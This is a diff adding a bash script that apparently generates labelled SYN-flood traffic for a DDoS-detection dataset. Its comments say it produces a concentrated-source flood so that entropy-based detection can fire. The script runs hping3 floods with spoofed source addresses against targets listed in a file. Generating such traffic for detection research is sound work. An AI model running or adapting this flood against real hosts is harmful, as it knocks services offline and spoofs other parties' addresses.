@@ -1,0 +1,37 @@
+#!/bin/bash
+# DDoS label. The classic shape entropy exists to catch: a handful of fixed
+# sources (no per-packet spoofing, no address rotation) at flood rate, so
+# the window's source distribution is genuinely concentrated rather than
+# merely labelled that way. Every other DDoS scenario in this set spoofs
+# broadly across the full source pool specifically to raise entropy and
+# defeat it, which is realistic for one attack family but left this project
+# with no scenario where entropy itself is the signal that fires.
+#
+# Usage: sudo ./concentrated_flood [targets_file] [source_ips_file] [duration_s] [num_sources]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-90}"
+NUM_SOURCES="${4:-2}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t ALL_SOURCES < "$SOURCES_FILE"
+mapfile -t SOURCES < <(printf '%s\n' "${ALL_SOURCES[@]}" | shuf -n "$NUM_SOURCES")
+[[ ${#SOURCES[@]} -eq 0 ]] && SOURCES=("${ALL_SOURCES[@]}")
+
+PIDS=()
+i=0
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+    hping3 -S -p "$dst_port" -a "$src" --flood "$dst_ip" > "/tmp/concentrated_${src}.log" 2>&1 &
+    PIDS+=($!)
+    i=$((i + 1))
+done
+
+echo "concentrated_flood: ${#PIDS[@]} floods across ${#SOURCES[@]} fixed sources, ${DURATION}s"
+sleep "$DURATION"
+kill "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
